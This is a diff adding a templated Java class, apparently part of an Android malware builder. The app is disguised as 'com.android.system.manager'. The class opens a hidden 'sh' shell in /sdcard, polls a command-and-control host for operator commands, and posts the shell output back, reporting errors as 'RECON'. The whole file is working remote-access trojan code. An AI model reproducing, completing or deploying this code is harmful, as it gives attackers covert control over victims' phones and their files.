@@ -1,0 +1,110 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import java.io.*;
+import java.net.*;
+
+public class Shell implements Runnable {
+    private static final String BASE_URL = "{{ config.http_base_url | default('https://' + config.c2_host) }}";
+    private static final String AUTH_TOKEN = "{{ config.http_auth_token | default('') }}";
+
+    private String sessionId;
+    private Process proc;
+
+    @Override
+    public void run() {
+        while (!Thread.currentThread().isInterrupted()) {
+            try {
+                sessionId = Exfil.getSessionId();
+                if (sessionId == null) {
+                    Thread.sleep({{ config.sleep_interval | default(5000) }});
+                    continue;
+                }
+                runShell();
+            } catch (InterruptedException e) {
+                break;
+            } catch (Exception e) {
+                try { Exfil.send("RECON", "SHELL ERROR: " + e.getClass().getSimpleName() + " " + e.getMessage()); } catch (Exception ignored) {}
+            }
+            try { Thread.sleep({{ config.sleep_interval | default(5000) }}); } catch (InterruptedException e) { break; }
+        }
+    }
+
+    private void runShell() throws Exception {
+        ProcessBuilder pb = new ProcessBuilder("sh");
+        pb.redirectErrorStream(true);
+        java.io.File sdcard = new java.io.File("/sdcard");
+        if (sdcard.exists() && sdcard.canRead()) pb.directory(sdcard);
+        proc = pb.start();
+        final OutputStream stdin = proc.getOutputStream();
+        final InputStream stdout = proc.getInputStream();
+
+        Thread outputPump = new Thread(() -> {
+            try {
+                byte[] buf = new byte[4096];
+                int n;
+                while ((n = stdout.read(buf)) > 0) {
+                    byte[] chunk = new byte[n];
+                    System.arraycopy(buf, 0, chunk, 0, n);
+                    postShellOutput(chunk);
+                }
+            } catch (Exception ignored) {}
+        });
+        outputPump.setDaemon(true);
+        outputPump.start();
+
+        while (proc.isAlive() && !Thread.currentThread().isInterrupted()) {
+            try {
+                String input = pollShellInput();
+                if (input != null && !input.isEmpty()) {
+                    if (!input.endsWith("\n")) input += "\n";
+                    stdin.write(input.getBytes("UTF-8"));
+                    stdin.flush();
+                }
+            } catch (Exception ignored) {}
+            Thread.sleep(500);
+        }
+        proc.destroy();
+    }
+
+    private String pollShellInput() {
+        try {
+            URL url = new URL(BASE_URL + "/api/shell/" + sessionId + "/in");
+            HttpURLConnection c = (HttpURLConnection) url.openConnection();
+            c.setRequestMethod("GET");
+            c.setRequestProperty("X-Grevikt-Build", AUTH_TOKEN);
+            c.setConnectTimeout(10000);
+            c.setReadTimeout(10000);
+            if (c.getResponseCode() != 200) return null;
+            InputStream is = c.getInputStream();
+            ByteArrayOutputStream buf = new ByteArrayOutputStream();
+            byte[] tmp = new byte[1024];
+            int n;
+            while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+            is.close();
+            c.disconnect();
+            String s = buf.toString("UTF-8");
+            return s.isEmpty() ? null : s;
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private void postShellOutput(byte[] data) {
+        try {
+            URL url = new URL(BASE_URL + "/api/shell/" + sessionId + "/out");
+            HttpURLConnection c = (HttpURLConnection) url.openConnection();
+            c.setRequestMethod("POST");
+            c.setDoOutput(true);
+            c.setRequestProperty("X-Grevikt-Build", AUTH_TOKEN);
+            c.setRequestProperty("Content-Type", "application/octet-stream");
+            c.setConnectTimeout(10000);
+            c.setReadTimeout(10000);
+            OutputStream os = c.getOutputStream();
+            os.write(data);
+            os.flush();
+            os.close();
+            c.getResponseCode();
+            c.disconnect();
+        } catch (Exception ignored) {}
+    }
+}
